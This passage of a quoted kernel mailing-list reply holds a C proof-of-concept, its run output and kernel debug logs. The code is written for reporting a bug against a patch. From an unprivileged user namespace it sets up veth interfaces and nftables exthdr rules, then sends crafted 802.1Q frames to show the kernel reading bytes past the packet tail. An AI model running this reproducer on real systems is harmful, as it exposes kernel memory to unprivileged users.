+> >         return p + NLA_ALIGN(a->nla_len);
+> > }
+> > static char *put_str(char *p, int t, const char *s) { return put(p, t,
+> > s, strlen(s) + 1); }
+> > static char *put_be32(char *p, int t, uint32_t v) { v = htonl(v);
+> > return put(p, t, &v, 4); }
+> > static char *nest(char **p, int type)
+> > {
+> >         struct nlattr *a = (struct nlattr *)*p;
+> > 
+> >         a->nla_type = type | NLA_F_NESTED;
+> >         *p += NLA_HDRLEN;
+> >         return (char *)a;
+> > }
+> > static void nest_end(char *a, char *p) { ((struct nlattr *)a)->nla_len
+> > = p - a; }
+> > 
+> > /* ---------------------------------------------------------------- setup */
+> > 
+> > static void write_file(const char *path, const char *s)
+> > {
+> >         int fd = open(path, O_WRONLY);
+> > 
+> >         if (fd < 0 || write(fd, s, strlen(s)) < 0)
+> >                 die(path);
+> >         close(fd);
+> > }
+> > 
+> > static void enter_ns(void)
+> > {
+> >         char map[32];
+> >         uid_t uid = getuid();
+> >         gid_t gid = getgid();
+> > 
+> >         if (unshare(CLONE_NEWUSER | CLONE_NEWNET) < 0)
+> >                 die("unshare");
+> >         write_file("/proc/self/setgroups", "deny");
+> >         snprintf(map, sizeof(map), "0 %d 1", uid);
+> >         write_file("/proc/self/uid_map", map);
+> >         snprintf(map, sizeof(map), "0 %d 1", gid);
+> >         write_file("/proc/self/gid_map", map);
+> > }
+> > 
+> > static void rtnl_veth(void)
+> > {
+> >         char buf[512] = {}, *p, *li, *id, *peer;
+> >         struct nlmsghdr *h = (struct nlmsghdr *)buf;
+> >         int fd = socket(AF_NETLINK, SOCK_RAW, NETLINK_ROUTE);
+> > 
+> >         h->nlmsg_type = RTM_NEWLINK;
+> >         h->nlmsg_flags = NLM_F_REQUEST | NLM_F_CREATE | NLM_F_EXCL;
+> >         p = (char *)NLMSG_DATA(h) + NLMSG_ALIGN(sizeof(struct ifinfomsg));
+> >         p = put_str(p, IFLA_IFNAME, "vp0");
+> >         li = nest(&p, IFLA_LINKINFO);
+> >         p = put(p, IFLA_INFO_KIND, "veth", 4);
+> >         id = nest(&p, IFLA_INFO_DATA);
+> >         peer = nest(&p, 1 /* VETH_INFO_PEER */);
+> >         p += sizeof(struct ifinfomsg);
+> >         p = put_str(p, IFLA_IFNAME, "vp1");
+> >         nest_end(peer, p);
+> >         nest_end(id, p);
+> >         nest_end(li, p);
+> >         h->nlmsg_len = p - buf;
+> >         if (fd < 0 || send(fd, buf, h->nlmsg_len, 0) < 0)
+> >                 die("RTM_NEWLINK");
+> >         close(fd);
+> > }
+> > 
+> > static void link_up(const char *name)
+> > {
+> >         struct ifreq ifr = {};
+> >         int fd = socket(AF_INET, SOCK_DGRAM, 0);
+> > 
+> >         strncpy(ifr.ifr_name, name, IFNAMSIZ - 1);
+> >         if (ioctl(fd, SIOCGIFFLAGS, &ifr) < 0)
+> >                 die("SIOCGIFFLAGS");
+> >         ifr.ifr_flags |= IFF_UP;
+> >         if (ioctl(fd, SIOCSIFFLAGS, &ifr) < 0)
+> >                 die("SIOCSIFFLAGS");
+> >         close(fd);
+> > }
+> > 
+> > /* ------------------------------------------------------------- nftables */
+> > 
+> > static char *msg(char *cur, int type, int flags)
+> > {
+> >         struct nlmsghdr *h = (struct nlmsghdr *)cur;
+> >         struct nfgen *g = (struct nfgen *)NLMSG_DATA(h);
+> > 
+> >         memset(h, 0, NLMSG_HDRLEN + sizeof(*g));
+> >         h->nlmsg_type = (NFNL_SUBSYS_NFTABLES << 8) | type;
+> >         h->nlmsg_flags = NLM_F_REQUEST | flags;
+> >         h->nlmsg_seq = ++seq;
+> >         g->family = NFPROTO_NETDEV;
+> >         return cur + NLMSG_HDRLEN + sizeof(*g);
+> > }
+> > static char *msg_end(char *cur, char *p) { ((struct nlmsghdr
+> > *)cur)->nlmsg_len = p - cur; return p; }
+> > static char *batch(char *cur, int type)
+> > {
+> >         struct nlmsghdr *h = (struct nlmsghdr *)cur;
+> >         struct nfgen *g = (struct nfgen *)NLMSG_DATA(h);
+> > 
+> >         memset(h, 0, NLMSG_HDRLEN + sizeof(*g));
+> >         h->nlmsg_type = type;
+> >         h->nlmsg_flags = NLM_F_REQUEST;
+> >         h->nlmsg_seq = ++seq;
+> >         h->nlmsg_len = NLMSG_HDRLEN + sizeof(*g);
+> >         g->res_id = htons(NFNL_SUBSYS_NFTABLES);
+> >         return cur + h->nlmsg_len;
+> > }
+> > 
+> > static void nft_commit(char *buf, char *end)
+> > {
+> >         char rb[8192];
+> >         int n;
+> > 
+> >         if (send(nl, buf, end - buf, 0) < 0)
+> >                 die("nft send");
+> >         while ((n = recv(nl, rb, sizeof(rb), MSG_DONTWAIT)) > 0) {
+> >                 struct nlmsghdr *r = (struct nlmsghdr *)rb;
+> > 
+> >                 for (; NLMSG_OK(r, n); r = NLMSG_NEXT(r, n)) {
+> >                         struct nlmsgerr *e = (struct nlmsgerr *)NLMSG_DATA(r);
+> > 
+> >                         if (r->nlmsg_type == NLMSG_ERROR && e->error) {
+> >                                 errno = -e->error;
+> >                                 die("nft batch");
+> >                         }
+> >                 }
+> >         }
+> > }
+> > 
+> > static char *rule(char *cur, int t)
+> > {
+> >         uint8_t ud = t, one = 1;
+> >         char *p, *ex, *e, *d, *v;
+> > 
+> >         p = msg(cur, NFT_MSG_NEWRULE, NLM_F_CREATE | NLM_F_APPEND | NLM_F_ACK);
+> >         p = put_str(p, NFTA_RULE_TABLE, "t");
+> >         p = put_str(p, NFTA_RULE_CHAIN, "c");
+> >         p = put(p, NFTA_RULE_USERDATA, &ud, 1);
+> >         ex = nest(&p, NFTA_RULE_EXPRESSIONS);
+> > 
+> >         e = nest(&p, NFTA_LIST_ELEM);                   /* exthdr ipv6
+> > type t exists */
+> >         p = put_str(p, NFTA_EXPR_NAME, "exthdr");
+> >         d = nest(&p, NFTA_EXPR_DATA);
+> >         p = put_be32(p, NFTA_EXTHDR_DREG, NFT_REG_1);
+> >         p = put(p, NFTA_EXTHDR_TYPE, &ud, 1);
+> >         p = put_be32(p, NFTA_EXTHDR_OFFSET, 0);
+> >         p = put_be32(p, NFTA_EXTHDR_LEN, 1);
+> >         p = put_be32(p, NFTA_EXTHDR_FLAGS, NFT_EXTHDR_F_PRESENT);
+> >         nest_end(d, p);
+> >         nest_end(e, p);
+> > 
+> >         e = nest(&p, NFTA_LIST_ELEM);                   /* cmp reg1 == 1 */
+> >         p = put_str(p, NFTA_EXPR_NAME, "cmp");
+> >         d = nest(&p, NFTA_EXPR_DATA);
+> >         p = put_be32(p, NFTA_CMP_SREG, NFT_REG_1);
+> >         p = put_be32(p, NFTA_CMP_OP, 0 /* NFT_CMP_EQ */);
+> >         v = nest(&p, NFTA_CMP_DATA);
+> >         p = put(p, NFTA_DATA_VALUE, &one, 1);
+> >         nest_end(v, p);
+> >         nest_end(d, p);
+> >         nest_end(e, p);
+> > 
+> >         e = nest(&p, NFTA_LIST_ELEM);                   /* counter */
+> >         p = put_str(p, NFTA_EXPR_NAME, "counter");
+> >         nest_end(e, p);
+> > 
+> >         nest_end(ex, p);
+> >         return msg_end(cur, p);
+> > }
+> > 
+> > static void nft_setup(void)
+> > {
+> >         static char buf[65536];
+> >         char *cur, *p, *hk;
+> >         int t = 0, i;
+> > 
+> >         nl = socket(AF_NETLINK, SOCK_RAW, NETLINK_NETFILTER);
+> >         if (nl < 0)
+> >                 die("NETLINK_NETFILTER");
+> > 
+> >         cur = batch(buf, NFNL_MSG_BATCH_BEGIN);
+> >         p = msg(cur, NFT_MSG_NEWTABLE, NLM_F_CREATE | NLM_F_ACK);
+> >         p = put_str(p, NFTA_TABLE_NAME, "t");
+> >         cur = msg_end(cur, p);
+> >         p = msg(cur, NFT_MSG_NEWCHAIN, NLM_F_CREATE | NLM_F_ACK);
+> >         p = put_str(p, NFTA_CHAIN_TABLE, "t");
+> >         p = put_str(p, NFTA_CHAIN_NAME, "c");
+> >         p = put_str(p, NFTA_CHAIN_TYPE, "filter");
+> >         hk = nest(&p, NFTA_CHAIN_HOOK);
+> >         p = put_be32(p, NFTA_HOOK_HOOKNUM, 0 /* NF_NETDEV_INGRESS */);
+> >         p = put_be32(p, NFTA_HOOK_PRIORITY, 0);
+> >         p = put_str(p, NFTA_HOOK_DEV, "vp1");
+> >         nest_end(hk, p);
+> >         cur = msg_end(cur, p);
+> >         cur = batch(cur, NFNL_MSG_BATCH_END);
+> >         nft_commit(buf, cur);
+> > 
+> >         while (t < 256) {
+> >                 cur = batch(buf, NFNL_MSG_BATCH_BEGIN);
+> >                 for (i = 0; i < 32 && t < 256; i++)
+> >                         cur = rule(cur, t++);
+> >                 cur = batch(cur, NFNL_MSG_BATCH_END);
+> >                 nft_commit(buf, cur);
+> >         }
+> > }
+> > 
+> > /* nf_tables dumps nests without NLA_F_NESTED, so walk the levels by hand */
+> > #define for_each_nla(x, a, len, rem)
+> >          \
+> >         for (x = (struct nlattr *)(a), rem = (len);
+> >          \
+> >             rem >= NLA_HDRLEN && x->nla_len >= NLA_HDRLEN &&
+> > x->nla_len <= rem; \
+> >             rem -= NLA_ALIGN(x->nla_len),
+> >          \
+> >             x = (struct nlattr *)((char *)x + NLA_ALIGN(x->nla_len)))
+> > #define NLA_DATA(x)     ((char *)(x) + NLA_HDRLEN)
+> > #define NLA_LEN(x)      ((x)->nla_len - NLA_HDRLEN)
+> > 
+> > /* rule -> userdata (T) and expressions/elem/data/COUNTER_PACKETS */
+> > static void parse_rule(char *a, int len)
+> > {
+> >         struct nlattr *r, *el, *ex, *c;
+> >         int r1, r2, r3, r4, t = -1;
+> >         uint64_t pk = 0;
+> > 
+> >         for_each_nla(r, a, len, r1) {
+> >                 if (r->nla_type == NFTA_RULE_USERDATA)
+> >                         t = (uint8_t)NLA_DATA(r)[0];
+> >                 if (r->nla_type != NFTA_RULE_EXPRESSIONS)
+> >                         continue;
+> >                 for_each_nla(el, NLA_DATA(r), NLA_LEN(r), r2) {
+> >                         bool counter = false;
+> > 
+> >                         for_each_nla(ex, NLA_DATA(el), NLA_LEN(el), r3) {
+> >                                 if (ex->nla_type == NFTA_EXPR_NAME)
+> >                                         counter =
+> > !strcmp(NLA_DATA(ex), "counter");
+> >                                 else if (ex->nla_type ==
+> > NFTA_EXPR_DATA && counter)
+> >                                         for_each_nla(c, NLA_DATA(ex),
+> > NLA_LEN(ex), r4)
+> >                                                 if (c->nla_type ==
+> > NFTA_COUNTER_PACKETS)
+> >                                                         pk =
+> > be64toh(*(uint64_t *)NLA_DATA(c));
+> >                         }
+> >                 }
+> >         }
+> >         if (t >= 0)
+> >                 cnt[t] = pk;
+> > }
+> > 
+> > static void read_counters(void)
+> > {
+> >         static char rb[1 << 18];
+> >         char buf[256], *p = msg(buf, NFT_MSG_GETRULE, NLM_F_DUMP);
+> >         int n;
+> > 
+> >         p = put_str(p, NFTA_RULE_TABLE, "t");
+> >         msg_end(buf, p);
+> >         if (send(nl, buf, ((struct nlmsghdr *)buf)->nlmsg_len, 0) < 0)
+> >                 die("GETRULE");
+> >         while ((n = recv(nl, rb, sizeof(rb), 0)) > 0) {
+> >                 struct nlmsghdr *r = (struct nlmsghdr *)rb;
+> > 
+> >                 for (; NLMSG_OK(r, n); r = NLMSG_NEXT(r, n)) {
+> >                         char *a = (char *)NLMSG_DATA(r) + sizeof(struct nfgen);
+> > 
+> >                         if (r->nlmsg_type == NLMSG_DONE ||
+> > r->nlmsg_type == NLMSG_ERROR)
+> >                                 return;
+> >                         parse_rule(a, (char *)r + r->nlmsg_len - a);
+> >                 }
+> >         }
+> > }
+> > 
+> > /* --------------------------------------------------------------- probes */
+> > 
+> > static void tx(const unsigned char *f, int len, uint16_t proto)
+> > {
+> >         struct sockaddr_ll sll = {};
+> > 
+> >         sll.sll_family = AF_PACKET;
+> >         sll.sll_ifindex = ifi;
+> >         sll.sll_protocol = htons(proto);
+> >         sll.sll_halen = ETH_ALEN;
+> >         if (sendto(pfd, f, len, 0, (struct sockaddr *)&sll, sizeof(sll)) < 0)
+> >                 die("sendto");
+> > }
+> > 
+> > int main(void)
+> > {
+> >         unsigned char probe[18] = {
+> >                 0xff, 0xff, 0xff, 0xff, 0xff, 0xff, 0x02, 0x02, 0x02,
+> > 0x02, 0x02, 0x02,
+> >                 0x81, 0x00,             /* ETH_P_8021Q */
+> >                 0x00, 0x64,             /* vid 100 */
+> >                 0x86, 0xdd,             /* inner: ETH_P_IPV6, then nothing */
+> >         };
+> >         uint64_t before[256];
+> >         cpu_set_t cs;
+> >         int r, t, hit = 0;
+> > 
+> >         setvbuf(stdout, NULL, _IONBF, 0);
+> >         CPU_ZERO(&cs);
+> >         CPU_SET(0, &cs);
+> >         sched_setaffinity(0, sizeof(cs), &cs);
+> > 
+> >         if (getuid() == 0) {                    /* drop to an
+> > unprivileged user */
+> >                 setgroups(0, NULL);
+> >                 if (setresgid(1000, 1000, 1000) || setresuid(1000, 1000, 1000))
+> >                         die("drop privileges");
+> >                 prctl(PR_SET_DUMPABLE, 1);      /* lets us write our
+> > own uid_map */
+> >         }
+> >         printf("[*] uid=%d\n", getuid());
+> >         enter_ns();
+> >         /* keep IPv6 autoconf traffic off the veths */
+> >         write_file("/proc/sys/net/ipv6/conf/all/disable_ipv6", "1");
+> >         write_file("/proc/sys/net/ipv6/conf/default/disable_ipv6", "1");
+> >         rtnl_veth();
+> >         link_up("vp0");
+> >         link_up("vp1");
+> >         nft_setup();
+> > 
+> >         pfd = socket(AF_PACKET, SOCK_RAW, 0);
+> >         ifi = if_nametoindex("vp0");
+> >         if (pfd < 0 || !ifi)
+> >                 die("AF_PACKET");
+> > 
+> > 
+> >         printf("[*] sending %d 18-byte 802.1Q probes with no IPv6
+> > header\n", ROUNDS);
+> >         read_counters();
+> >         memcpy(before, cnt, sizeof(before));
+> >         for (r = 0; r < ROUNDS; r++) {
+> >                 tx(probe, sizeof(probe), ETH_P_8021Q);
+> >                 usleep(20000);
+> >         }
+> >         read_counters();
+> >         for (t = 0; t < 256; t++) {
+> >                 if (cnt[t] == before[t])
+> >                         continue;
+> >                 printf("    rule 0x%02x fired %llu/%d: kernel read
+> > byte 0x%02x past skb tail\n",
+> >                       t, (unsigned long long)(cnt[t] - before[t]), ROUNDS, t);
+> >                 hit += cnt[t] - before[t];
+> >         }
+> >         printf("[%c] %d/%d probes leaked a byte from past the end of
+> > the packet\n",
+> >               hit ? '+' : '-', hit, ROUNDS);
+> >         return !hit;
+> > }
+> > ```
+> > 
+> > My run output of your attached patch:
+> > ```log
+> > [*] sending 64 18-byte 802.1Q probes with no IPv6 header
+> >     rule 0x01 fired 25/64: kernel read byte 0x01 past skb tail
+> >     rule 0x02 fired 2/64: kernel read byte 0x02 past skb tail
+> >     rule 0x03 fired 1/64: kernel read byte 0x03 past skb tail
+> >     rule 0x74 fired 1/64: kernel read byte 0x74 past skb tail
+> > ...
+> > ```
+> > 
+> > I also confirmed the same result after inserting some debug to the kernel.
+> > 
+> > ```log
+> > [    4.041624] DBG_OOB head=ffff888021df96c0 nh=20 tail=20 end=384
+> > byte=0x00 ptr16_23(head+544)=0xdf
+> > [    4.061809] DBG_OOB head=ffff888021df9a00 nh=20 tail=20 end=384
+> > byte=0x00 ptr16_23(head+544)=0xdf
+> > [    4.081970] DBG_OOB head=ffff888021df63c0 nh=20 tail=20 end=384
+> > byte=0x00 ptr16_23(head+544)=0xdf
+> > [    4.102192] DBG_OOB head=ffff888021df6080 nh=20 tail=20 end=384
+> > byte=0x00 ptr16_23(head+544)=0xdf
+> > [    4.122357] DBG_OOB head=ffff888021de5a00 nh=20 tail=20 end=384
+> > byte=0x01 ptr16_23(head+544)=0xde
+> > ...
+> > ```
+> > 
